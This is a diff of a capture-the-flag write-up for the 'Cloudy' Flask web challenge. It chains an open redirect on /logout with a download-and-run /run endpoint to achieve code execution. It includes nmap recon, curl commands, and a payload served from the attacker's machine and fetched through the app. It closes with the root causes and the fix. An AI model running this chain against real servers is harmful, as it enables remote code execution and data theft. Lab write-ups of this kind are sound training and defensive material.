@@ -2,7 +2,9 @@
 
 ## Overview
 
-Cloudy is a web challenge, a Flask dashboard behind nginx with two containers: the app itself (uwsgi as root, SAFE_USER=troll) and an internal nginx the app fetches through. The source zip ships with the challenge, and reading app.py and the docker-compose first tells you the exact internal URL shape and the execution principal. The flag lives at /flag.txt (774, readable by troll).
+<strong>Difficulty:</strong> Hard | <strong>OS:</strong> Linux | <strong>Points:</strong> 400
+
+Cloudy is a web challenge. A Flask dashboard sits behind nginx. The challenge ships its source, and the source is the whole hint. The source zip is the first thing to read, before any probing. /run is a download-and-run endpoint, and /logout has an open redirect. Register, point /run at /logout with a redirect to our server, and the app fetches our Python file through its own nginx, executes it as troll, and shows the output on /history. The stdout reflection is what makes the exploit clean: no blind step, the flag comes back in the HTTP response. The flag is at /flag.txt, mode 774, readable by troll.
 
 ## Recon
 
@@ -10,13 +12,21 @@ Cloudy is a web challenge, a Flask dashboard behind nginx with two containers: t
 $ nmap -Pn -p- --min-rate 2000 -T4 10.10.100.6
 PORT      STATE SERVICE
 27025/tcp open  unknown
-$ curl -sk http://10.10.100.6:27025/ | grep -o "<title>[^<]*"
-$ # Flask dashboard, register and login with any credentials
 ```
 
-## Enumeration: the source
+Port 27025 serves the dashboard with a login and a register form. Any credentials work, the user store is a local dict. Create an account and get a session cookie:
 
-The challenge ships a source zip. The core feature, /run, is a download-and-run endpoint. The full handler from app.py:
+```bash
+$ curl -sk -c c.txt -X POST "http://10.10.100.6:27025/register" -d "username=u&password=p"
+```
+
+![the Cloudy dashboard on port 27025](images/cloudy/t1_cloudy.png)
+
+The register endpoint creates the dict entry and sets a session cookie, kept in c.txt. The run form takes one field named file. After login there is a run form, a history page and a logout link. Nothing else on the box is exposed.
+
+## Source review
+
+docker-compose defines two containers. demo_cloud_flask is the app, uwsgi running as root with SAFE_USER=troll. demo_cloud_nginx is the proxy. The app's HOSTNAME env is http://demo_cloud_nginx/. The flag is at /flag.txt, 774, so troll can read it. The interesting handler is in app.py:
 
 ```bash
 @app.route('/run', methods=['POST'])
@@ -26,26 +36,19 @@ def run():
         if not request.form.get('file'):
             return abort(404)
         file_url = request.form.get('file')
-        file_url = f'{HOSTNAME}{file_url}'          # (1) prefix, not a join of a trusted base
-        try:
-            r = requests.get(file_url, allow_redirects=True)   # (2) server-side fetch, follows redirects
-        except Exception as e:
-            return abort(404)
+        file_url = f'{HOSTNAME}{file_url}'              # attacker controls the path
+        r = requests.get(file_url, allow_redirects=True)   # follows redirects
         fp = tempfile.NamedTemporaryFile(delete=True)
         with open(fp.name, 'w') as f:
-            f.write(r.text)                          # (3) fetched body written to disk
+            f.write(r.text)                             # fetched body written to disk
         os.chmod(fp.name, 0o777)
-        fp.file.close()
-        try:
-            output = subprocess.check_output(
-                ['runuser', '-l', SAFE_USER, '-c', f'python {fp.name}'])   # (4) EXECUTED
-        except Exception as e:
-            return abort(404)
-        local_db[username]['history'].append(output)  # (5) output reflected on /history
-        return render_template('history.html', history=local_db[username]['history'])
+        output = subprocess.check_output(
+            ['runuser', '-l', SAFE_USER, '-c', f'python {fp.name}'])   # as troll
+        local_db[username]['history'].append(output)    # stdout reflected on /history
+    ...
 ```
 
-The redirect that closes the loop, /logout, has an unvalidated open redirect:
+The other half is in the same file. /logout takes a redirect parameter and does not validate it:
 
 ```bash
 @app.route('/logout', methods=['GET'])
@@ -55,24 +58,61 @@ def logout():
     return redirect(redirect_url)
 ```
 
-The chain: (1) the URL is HOSTNAME plus the attacker value, so the fetch always starts on the internal nginx but the path is ours; (2) redirects are followed blindly; (3) the response body is saved; (4) it is executed with python as troll; (5) the stdout is shown on /history.
+Put together: HOSTNAME plus our path always starts on the internal nginx. A path of /logout hits the open redirect, requests.get follows it, and the body it finally gets is our file. That body is then executed.
+
+We read the handler as five steps. Step one prefixes the internal host onto our path. Step two fetches it with redirects enabled. Step three writes the final body to a temporary file and chmods it 777. Step four starts python on that file under runuser as troll. Step five appends the stdout to the user's history.
 
 ## Exploit
 
-Register, serve a payload, then point /run at the internal /logout with a redirect to my server:
+We write the payload, serve it on port 8892, then fire /run. The file parameter becomes the path part of an internal URL, and the redirect query string survives the trip:
 
 ```bash
-$ curl -sk -c c.txt -X POST "http://10.10.100.6:27025/register" -d "username=u&password=p"
 $ cat > evil.py << 'PYEOF'
 print(open("/flag.txt").read())
 PYEOF
-$ # serve evil.py on 8892
+$ python3 -m http.server 8892
+```
+
+```bash
 $ curl -sk -b c.txt -X POST "http://10.10.100.6:27025/run" \
     -d "file=/logout?redirect=http://10.10.0.186:8892/evil.py"
 $ curl -sk -b c.txt "http://10.10.100.6:27025/history"
 nestcon{cloudy_bce237a6fe59}
 ```
 
+On the server the request goes to http://demo_cloud_nginx/logout?redirect=http://10.10.0.186:8892/evil.py. nginx hands it to the app, /logout answers 302 with our URL, requests follows it, and our file is the final body. The app writes that body to a NamedTemporaryFile, chmods it 777, and runs runuser -l troll -c python <path>. The output is appended to the session user's history and rendered by the same response.
+
+The /run response and /history both render the history, and the output of the executed file is in it. The flag comes back in the page. No shell, no blind step.
+
 ![the download-and-run chain and the flag on history](images/cloudy/t2_flag.png)
 
-Why it works: the file parameter is not restricted to the intended paths, so any path on the internal host works, including /logout. The redirect target is never re-validated, which turns the internal fetch into an arbitrary URL fetch that doubles as the code delivery channel. The fetched body is trusted as code and executed, the whole feature is a download-and-run endpoint with no sandboxing and no source restriction. The pattern to remember: a download-and-run endpoint plus any unvalidated redirect on the same host equals SSRF into a self-redirect into code execution with visible output.
+## Why it works
+
+Three small trust mistakes line up. The file parameter is not restricted to the intended paths, so the internal fetch can hit any route, including /logout. The HOSTNAME prefix pins the first hop to demo_cloud_nginx, but the path and the redirect are still free. The redirect target is never re-validated, so the internal fetch becomes a fetch of our choosing. And the fetched body is trusted as code, because the whole feature is a download-and-run. There is no sandbox and no source check. The output is reflected on /history, which makes this a clean readback channel instead of a blind RCE. The fix is short: allowlist the file value, remove the redirect parameter or restrict it to local paths, and stop executing fetched content.
+
+## Attack chain
+
+```bash
+Recon -> Flask dashboard on :27025 -> register/login (any credentials)
+  |
+  v
+Source review: /run = download-and-run, /logout = open redirect
+  |
+  v
+POST /run file=/logout?redirect=http://ATTACKER:8892/evil.py
+  |
+  v
+App fetches http://demo_cloud_nginx/logout?redirect=http://ATTACKER:8892/evil.py
+  |
+  v
+/logout 302 -> requests.get follows to attacker -> evil.py body
+  |
+  v
+body saved to a 777 temp file -> runuser -l troll -c python <file>
+  |
+  v
+stdout appended to history -> /history
+  |
+  v
+print(open("/flag.txt").read()) -> flag
+```
